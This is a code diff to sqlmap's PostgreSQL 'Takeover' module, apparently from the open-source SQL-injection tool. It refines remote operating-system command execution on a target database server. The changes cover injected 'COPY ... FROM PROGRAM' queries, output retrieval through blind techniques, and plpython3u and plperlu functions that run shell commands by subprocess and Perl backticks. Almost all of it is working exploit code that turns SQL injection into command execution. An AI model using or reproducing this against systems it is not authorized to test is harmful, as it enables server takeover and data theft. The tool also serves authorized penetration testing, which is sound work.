@@ -1,7 +1,7 @@
 #!/usr/bin/env python
 
 """
-Copyright (c) 2006-2026 sqlmap developers (https://sqlmap.org)
+Copyright (c) 2006-2027 sqlmap developers (https://sqlmap.org)
 See the file 'LICENSE' for copying permission
 """
 
@@ -16,8 +16,10 @@ from lib.core.common import isListLike
 from lib.core.common import isNoneValue
 from lib.core.common import isStackingAvailable
 from lib.core.common import randomStr
+from lib.core.common import unArrayizeValue
 from lib.core.compat import LooseVersion
 from lib.core.convert import getText
+from lib.core.convert import getUnicode
 from lib.core.data import conf
 from lib.core.data import kb
 from lib.core.data import logger
@@ -34,7 +36,7 @@ class Takeover(GenericTakeover):
         if Backend.isOs(OS.WINDOWS):
             # The DLL can be in any folder where postgres user has
             # read/write/execute access is valid
-            # NOTE: by not specifing any path, it will save into the
+            # NOTE: by not specifying any path, it will save into the
             # data directory, on PostgreSQL 8.3 it is
             # C:\Program Files\PostgreSQL\8.3\data.
             self.udfRemoteFile = "%s.%s" % (self.udfSharedLibName, self.udfSharedLibExt)
@@ -86,7 +88,7 @@ class Takeover(GenericTakeover):
             inp = ", ".join(i for i in inpRet["input"])
             ret = inpRet["return"]
 
-            # Reference: http://www.postgresql.org/docs/8.3/interactive/sql-createfunction.html
+            # Reference: https://www.postgresql.org/docs/8.3/interactive/sql-createfunction.html
             inject.goStacked("DROP FUNCTION %s(%s)" % (udf, inp))
             inject.goStacked("CREATE OR REPLACE FUNCTION %s(%s) RETURNS %s AS '%s', '%s' LANGUAGE C RETURNS NULL ON NULL INPUT IMMUTABLE" % (udf, inp, ret, self.udfRemoteFile, udf))
 
@@ -103,21 +105,30 @@ class Takeover(GenericTakeover):
         output = None
 
         if isStackingAvailable() or conf.direct or inject.getGadget():
+            if not Backend.isOs(OS.WINDOWS):
+                cmd = "(%s\n)|tr -d '\\000-\\003\\015'" % cmd  # NOTE: whole output is being dropped in case of a non-zero exit status, NUL, (stray) CR or characters used below
+
+            # NOTE: otherwise whole output is being dropped in case of an invalid UTF-8 (e.g. binary) content
+            latin = inject.checkBooleanExpression("CURRENT_SETTING('server_encoding')='UTF8'")
+
             # Reference: https://medium.com/greenwolf-security/authenticated-arbitrary-command-execution-on-postgresql-9-3-latest-cd18945914d5
             self._forgedCmd = "DROP TABLE IF EXISTS %s;" % self.cmdTblName
             self._forgedCmd += "CREATE TABLE %s(%s text);" % (self.cmdTblName, self.tblField)
-            self._forgedCmd += "COPY %s FROM PROGRAM '%s';" % (self.cmdTblName, cmd.replace("'", "''"))
+            # NOTE: default (text) format fails on tabs and interprets backslashes inside of the command output
+            self._forgedCmd += "COPY %s FROM PROGRAM E'%s' WITH (FORMAT csv, DELIMITER E'\\x01', QUOTE E'\\x02', NULL E'\\x03'%s);" % (self.cmdTblName, cmd.replace("\\", "\\134").replace("'", "''"), ", ENCODING 'LATIN1'" if latin else "")  # NOTE: otherwise e.g. \x00 would be decoded inside of HTTP request
             inject.goStacked(self._forgedCmd)
 
-            query = "SELECT %s FROM %s" % (self.tblField, self.cmdTblName)
-            output = inject.getValue(query, resumeValue=False)
+            # NOTE: aggregated as blind techniques can't retrieve multiple rows
+            query = "SELECT COALESCE(STRING_AGG(%s,CHR(10)),' ') FROM %s" % (self.tblField, self.cmdTblName)
+            output = unArrayizeValue(inject.getValue(query, resumeValue=False, safeCharEncode=False))
 
-            if isListLike(output):
-                output = flattenValue(output)
-                output = filterNone(output)
-
-                if not isNoneValue(output):
-                    output = os.linesep.join(output)
+            if not (output or "").strip():
+                output = None
+            elif latin:
+                try:
+                    output = getUnicode(output).encode("latin1").decode("utf8")
+                except UnicodeError:
+                    pass
 
             self._cleanupCmd = "DROP TABLE %s" % self.cmdTblName
             inject.goStacked(self._cleanupCmd)
@@ -152,13 +163,14 @@ class Takeover(GenericTakeover):
             if isStackingAvailable() or conf.direct:
                 func = randomStr(lowercase=True)
 
-                for language, body in (("plpython3u", "import subprocess; return subprocess.check_output(cmd, shell=True).decode()"),
-                                       ("plperlu", "return `$_[0]`;")):
+                for language, body in (("plpython3u", "import subprocess; return subprocess.Popen(cmd, shell=True, stdout=subprocess.PIPE).communicate()[0].decode('utf8', 'replace')"),
+                                       ("plperlu", "my $c = $_[0]; utf8::encode($c); my $r = `$c`; utf8::decode($r); return $r;")):
                     inject.goStacked("CREATE EXTENSION IF NOT EXISTS %s" % language, silent=True)
                     inject.goStacked("CREATE OR REPLACE FUNCTION %s(cmd text) RETURNS text AS $$ %s $$ LANGUAGE %s" % (func, body, language), silent=True)
 
                     if (self._plRun(func, "echo 1") or "").strip() == '1':
                         kb.plExecFunc = func
+                        self.createSupportTbl(self.cmdTblName, self.tblField, "text")
 
                         infoMsg = "the back-end DBMS allows command execution via the '%s' procedural language" % language
                         logger.info(infoMsg)
@@ -173,4 +185,5 @@ class Takeover(GenericTakeover):
     def plExecCmd(self, cmd, silent=False):
         func = self._plExecFunc()
 
-        return self._plRun(func, cmd) if func else None
+        # NOTE: result has to be stored, as otherwise blind techniques would run the command for each one of the requests
+        return self.udfEvalCmd(cmd, udfName=func) if func else None
